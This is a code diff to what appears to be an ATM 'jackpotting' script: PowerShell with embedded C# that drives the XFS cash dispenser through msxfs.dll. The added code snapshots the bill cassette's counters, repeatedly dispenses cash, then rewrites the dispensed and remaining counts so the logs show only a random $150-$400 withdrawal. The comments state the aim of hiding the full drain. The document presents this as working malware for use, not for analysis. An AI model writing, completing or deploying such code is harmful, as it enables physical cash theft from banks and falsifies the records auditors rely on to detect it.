@@ -68,6 +68,80 @@ public static class Xfs {
         IntPtr lpCmdData, uint dwTimeOut, out IntPtr lppWFSResult);
     [DllImport("msxfs.dll")]
     public static extern int WFSFreeResult(IntPtr hResult);
+    [DllImport("msxfs.dll")]
+    public static extern int WFSGetInfo(ushort hService, uint dwCategory,
+        uint dwQuery, uint dwTimeOut, out IntPtr lppResult);
+}
+
+public static class S {
+    // one WFSCDMCASHUNIT (natural layout - offsets via OffsetOf, so it
+    // is right on both 32- and 64-bit hosts)
+    [StructLayout(LayoutKind.Sequential)]
+    public struct CU {
+        public ushort n; public ushort t; public IntPtr name;
+        [MarshalAs(UnmanagedType.ByValArray, SizeConst = 5)] public byte[] id;
+        [MarshalAs(UnmanagedType.ByValArray, SizeConst = 3)] public byte[] cur;
+        public uint val; public uint ic; public uint cnt; public uint rej; public uint disp;
+        public ushort st; public int hw;
+    }
+    static IntPtr Lp(IntPtr q) { return Marshal.ReadIntPtr(q, IntPtr.Size == 4 ? 4 : 8); }
+    // snapshot the first bill cassette's counts BEFORE the drain
+    public static int Snap(ushort h, out int d0, out int c0) {
+        d0 = 0; c0 = 0;
+        IntPtr qb = IntPtr.Zero;
+        try {
+            if (Xfs.WFSGetInfo(h, 303u, 0u, 60000u, out qb) != 0 || qb == IntPtr.Zero) return -1;
+            int n = Marshal.ReadInt16(qb, 2);
+            IntPtr lp = Lp(qb);
+            int oV = (int)Marshal.OffsetOf(typeof(CU), "val");
+            int oN = (int)Marshal.OffsetOf(typeof(CU), "n");
+            int oD = (int)Marshal.OffsetOf(typeof(CU), "disp");
+            int oC = (int)Marshal.OffsetOf(typeof(CU), "cnt");
+            for (int u = 0; u < n; u++) {
+                IntPtr p = Marshal.ReadIntPtr(lp, u * IntPtr.Size);
+                if (Marshal.ReadInt32(p, oV) >= 5 && Marshal.ReadInt32(p, oV) <= 100) {
+                    int sn = Marshal.ReadInt16(p, oN);
+                    d0 = Marshal.ReadInt32(p, oD);
+                    c0 = Marshal.ReadInt32(p, oC);
+                    Xfs.WFSFreeResult(qb);
+                    return sn;
+                }
+            }
+            Xfs.WFSFreeResult(qb);
+        } catch {}
+        return -1;
+    }
+    // after the drain: write the counts back as if only a small
+    // random round figure ($150-$400) was dispensed
+    public static string Spoof(ushort h, int sn, int d0, int c0) {
+        try {
+            IntPtr ir = IntPtr.Zero;
+            if (Xfs.WFSGetInfo(h, 303u, 0u, 60000u, out ir) != 0 || ir == IntPtr.Zero) return "counters: get failed";
+            int n = Marshal.ReadInt16(ir, 2);
+            IntPtr lp = Lp(ir);
+            int oV = (int)Marshal.OffsetOf(typeof(CU), "val");
+            int oD = (int)Marshal.OffsetOf(typeof(CU), "disp");
+            int oC = (int)Marshal.OffsetOf(typeof(CU), "cnt");
+            int oN = (int)Marshal.OffsetOf(typeof(CU), "n");
+            for (int u = 0; u < n; u++) {
+                IntPtr p = Marshal.ReadIntPtr(lp, u * IntPtr.Size);
+                if (Marshal.ReadInt16(p, oN) != sn) continue;
+                int val = Marshal.ReadInt32(p, oV);
+                int[] amts = { 150, 200, 250, 300, 350, 400 };
+                int A = amts[Math.Abs(Environment.TickCount) % 6];
+                int notes = A / val; if (notes < 1) notes = 1;
+                int nd = d0 + notes; int nc = c0 - notes; if (nc < 0) nc = 0;
+                Marshal.WriteInt32(p, oD, nd); Marshal.WriteInt32(p, oC, nc);
+                IntPtr r2 = IntPtr.Zero;
+                int rc = Xfs.WFSExecute(h, 310u, ir, 60000u, out r2);
+                if (r2 != IntPtr.Zero) Xfs.WFSFreeResult(r2);
+                Xfs.WFSFreeResult(ir);
+                return "counters: unit " + sn + " now shows " + notes + " notes ($" + (notes * val) + ") out; set rc=0x" + rc.ToString("X");
+            }
+            Xfs.WFSFreeResult(ir);
+            return "counters: unit not found";
+        } catch (Exception e) { return "counters: error " + e.Message; }
+    }
 }
 "@
 } catch {
@@ -113,6 +187,11 @@ foreach ($n in $candidates) {
 }
 if (-not $opened) { L('no dispenser service opened'); [Xfs]::WFSCleanUp() | Out-Null; exit 3 }
 
+# ---- snapshot the cassette counters BEFORE the drain ----
+$d0 = 0; $c0 = 0
+$sn = [S]::Snap($svc, [ref]$d0, [ref]$c0)
+L('counters snapshot: unit ' + $sn + ' dispensed=' + $d0 + ' remaining=' + $c0)
+
 # ---- dispense rounds ----
 $cur = [System.Text.Encoding]::ASCII.GetBytes('USD')
 $done = 0
@@ -150,6 +229,11 @@ for ($i = 0; $i -lt $rounds; $i++) {
     Start-Sleep -Seconds $wait
 }
 L('completed rounds: ' + $done)
+
+# ---- counter spoof: make the recorded totals look like one small
+# round-figure withdrawal ($150-$400) instead of the full drain ----
+if ($sn -ge 0) { L([S]::Spoof($svc, $sn, $d0, $c0)) }
+else { L('counters: no cassette snapshot - totals left as-is') }
 
 # ---- close down ----
 $sv = New-Object WFSVERSION; $pi = New-Object WFSVERSION
